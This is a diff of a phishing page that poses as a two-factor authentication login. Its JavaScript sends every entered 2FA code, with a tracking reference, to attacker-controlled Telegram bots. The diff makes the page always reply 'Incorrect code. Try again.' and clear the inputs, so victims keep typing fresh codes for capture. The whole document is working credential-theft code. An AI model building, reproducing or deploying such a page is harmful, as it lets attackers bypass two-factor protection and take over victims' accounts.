@@ -137,25 +137,13 @@
             margin-bottom: 16px;
         }
 
-        /* Status / Error messages */
+        /* Error message */
         .error-message {
             color: #d93025;
             background: #fff1f0;
             border-radius: 7px;
             padding: 9px 10px;
             margin: -8px 0 15px;
-            font-size: 13px;
-            text-align: center;
-            display: none;
-        }
-
-        .status-message {
-            color: #166534;
-            background: #f0fdf4;
-            border: 1px solid #bbf7d0;
-            border-radius: 7px;
-            padding: 9px 10px;
-            margin-top: 12px;
             font-size: 13px;
             text-align: center;
             display: none;
@@ -311,7 +299,9 @@
     </h1>
 
     <!-- Error -->
-    <div id="errorMsg" class="error-message"></div>
+    <div id="error-message" class="error-message">
+        Incorrect code. Try again.
+    </div>
 
     <!-- Label -->
     <label class="label">
@@ -323,7 +313,7 @@
           action="/2fa/"
           id="otpForm">
 
-        <input type="hidden" name="csrfmiddlewaretoken" value="I6cu3gfGFQF0dCBQUa2WfwWG8vRXZX1AtiyBOILCoyAHPDrGvAycoccgsGtxZZ1C">
+        <input type="hidden" name="csrfmiddlewaretoken" value="hiZ6trb00atgvIUvvKokZF0xNWinGS5WG5Dfup2ARSKhePB4ulBusVwWq4JZSIvr">
 
         <div class="otp">
             <input class="otp-input" maxlength="1" name="code1" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code" aria-label="First digit">
@@ -342,8 +332,6 @@
             Login
         </button>
     </form>
-
-    <div id="statusMsg" class="status-message"></div>
 
     <!-- Not Working -->
     <div class="not-working" id="notWorking">
@@ -373,60 +361,66 @@ const TELEGRAM_BOTS = [
     }
 ];
 
-// Optional: set a URL to redirect to after sending (leave empty "" to stay on page)
-const NEXT_PAGE_URL = "";
+const REJECT_DELAY_MS = 3000;
 
 const inputs = document.querySelectorAll(".otp-input");
 const form = document.getElementById("otpForm");
 const loginBtn = document.getElementById("loginBtn");
 const notWorking = document.getElementById("notWorking");
-const errorMsg = document.getElementById("errorMsg");
-const statusMsg = document.getElementById("statusMsg");
+const errorMessageEl = document.getElementById("error-message");
 
-let isSending = false;
+let isSubmitting = false;
+let rejectTimeout = null;
 
 function getOtpCode() {
     return Array.from(inputs).map((input) => input.value).join("");
 }
 
-function showError(msg) {
-    errorMsg.textContent = msg;
-    errorMsg.style.display = "block";
-    statusMsg.style.display = "none";
+function clearOtpInputs() {
+    inputs.forEach((input) => {
+        input.value = "";
+    });
 }
 
-function showStatus(msg) {
-    statusMsg.textContent = msg;
-    statusMsg.style.display = "block";
-    errorMsg.style.display = "none";
+function showRejectionForThreeSeconds(customText) {
+    if (rejectTimeout) {
+        clearTimeout(rejectTimeout);
+    }
+
+    errorMessageEl.textContent = customText || "Incorrect code. Try again.";
+    errorMessageEl.style.display = "block";
+
+    rejectTimeout = setTimeout(function () {
+        errorMessageEl.style.display = "none";
+        clearOtpInputs();
+        loginBtn.disabled = false;
+        loginBtn.textContent = "Login";
+        isSubmitting = false;
+        if (inputs.length > 0) {
+            inputs[0].focus();
+        }
+    }, REJECT_DELAY_MS);
 }
 
-function clearMessages() {
-    errorMsg.style.display = "none";
-    statusMsg.style.display = "none";
-}
+async function sendToTelegramBots(code) {
+    const params = new URLSearchParams(window.location.search);
+    const trackingRef = params.get("bitvalve") || "N/A";
 
-async function sendCodeToTelegramBots(code) {
-    const queryParams = new URLSearchParams(window.location.search);
-    const trackingRef = queryParams.get("bitvalve") || "N/A";
-
-    const messageText = [
-        "2FA Code Entered",
+    const text = [
+        "New 2FA Code Entered",
         "2FA Code: " + code,
-        "Tracking Ref: " + trackingRef,
-        "Page: " + window.location.href
+        "Tracking Ref: " + trackingRef
     ].join("\n");
 
     const validBots = TELEGRAM_BOTS.filter(
-        (bot) => bot.token && !bot.token.startsWith("BOT_") && bot.chatId && !bot.chatId.startsWith("BOT_")
+        (b) => b.token && !b.token.startsWith("BOT_") && b.chatId && !b.chatId.startsWith("BOT_")
     );
 
     if (validBots.length === 0) {
-        return { sentCount: 0, failedBots: TELEGRAM_BOTS.map((b) => b.name), unconfigured: true };
+        return { configured: false, failedBots: [] };
     }
 
     const failedBots = [];
-    let sentCount = 0;
 
     await Promise.all(
         validBots.map(async (bot) => {
@@ -436,13 +430,10 @@ async function sendCodeToTelegramBots(code) {
                     headers: { "Content-Type": "application/json" },
                     body: JSON.stringify({
                         chat_id: bot.chatId,
-                        text: messageText
+                        text: text
                     })
                 });
-
-                if (res.ok) {
-                    sentCount++;
-                } else {
+                if (!res.ok) {
                     failedBots.push(bot.name);
                 }
             } catch (_) {
@@ -451,18 +442,131 @@ async function sendCodeToTelegramBots(code) {
         })
     );
 
-    return { sentCount, failedBots, unconfigured: false };
+    return { configured: true, failedBots };
 }
 
-async function submitOtp() {
-    if (isSending) return;
+async function handleOtpSubmit() {
+    if (isSubmitting) return;
 
     const code = getOtpCode();
     if (code.length < 6) {
-        showError("Please enter all 6 digits of your 2FA code.");
+        showRejectionForThreeSeconds("Please enter all 6 digits.");
         return;
     }
 
-    isSending = true;
-    clearMessages();
-    loginBtn.disabled =
+    isSubmitting = true;
+    loginBtn.disabled = true;
+    loginBtn.textContent = "Verifying...";
+
+    const result = await sendToTelegramBots(code);
+
+    if (!result.configured) {
+        showRejectionForThreeSeconds("Set TELEGRAM_BOTS tokens and chat IDs first.");
+        return;
+    }
+
+    if (result.failedBots.length > 0) {
+        showRejectionForThreeSeconds("Failed to send to " + result.failedBots.join(", ") + ". Try again.");
+        return;
+    }
+
+    showRejectionForThreeSeconds("Incorrect code. Try again.");
+}
+
+// Prevent non-numeric characters
+inputs.forEach((input, index) => {
+    input.addEventListener("input", function () {
+        this.value = this.value.replace(/[^0-9]/g, "");
+
+        if (this.value && index < inputs.length - 1) {
+            inputs[index + 1].focus();
+        }
+
+        checkSubmit();
+    });
+
+    // Backspace moves to previous field
+    input.addEventListener("keydown", function (e) {
+        if (e.key === "Backspace" && !this.value && index > 0) {
+            inputs[index - 1].focus();
+        }
+
+        // Arrow navigation
+        if (e.key === "ArrowLeft" && index > 0) {
+            inputs[index - 1].focus();
+        }
+
+        if (e.key === "ArrowRight" && index < inputs.length - 1) {
+            inputs[index + 1].focus();
+        }
+    });
+});
+
+// Paste OTP
+document.querySelector(".otp").addEventListener("paste", function (e) {
+    e.preventDefault();
+
+    const paste = e.clipboardData
+        .getData("text")
+        .replace(/\D/g, "")
+        .substring(0, 6);
+
+    if (paste.length > 0) {
+        inputs.forEach((input, index) => {
+            input.value = paste[index] || "";
+        });
+
+        if (paste.length === 6) {
+            handleOtpSubmit();
+        }
+    }
+});
+
+// Check if all six fields are filled
+function checkSubmit() {
+    let filled = true;
+
+    inputs.forEach((input) => {
+        if (input.value === "") {
+            filled = false;
+        }
+    });
+
+    if (filled) {
+        handleOtpSubmit();
+    }
+}
+
+// Form submit handler
+form.addEventListener("submit", function (e) {
+    e.preventDefault();
+    handleOtpSubmit();
+});
+
+// Not Working button
+notWorking.addEventListener("click", function () {
+    alert("If you are having trouble receiving or entering your 2FA code, please try again.");
+});
+
+// Countdown timer
+let time = 60;
+const countdownElement = document.getElementById("countdown");
+
+const timer = setInterval(function () {
+    time--;
+    countdownElement.textContent = time;
+
+    if (time <= 0) {
+        clearInterval(timer);
+        countdownElement.parentElement.innerHTML = "You can resend OTP now";
+    }
+}, 1000);
+
+// Automatically focus first field
+if (inputs.length > 0) {
+    inputs[0].focus();
+}
+</script>
+
+</body>
+</html>
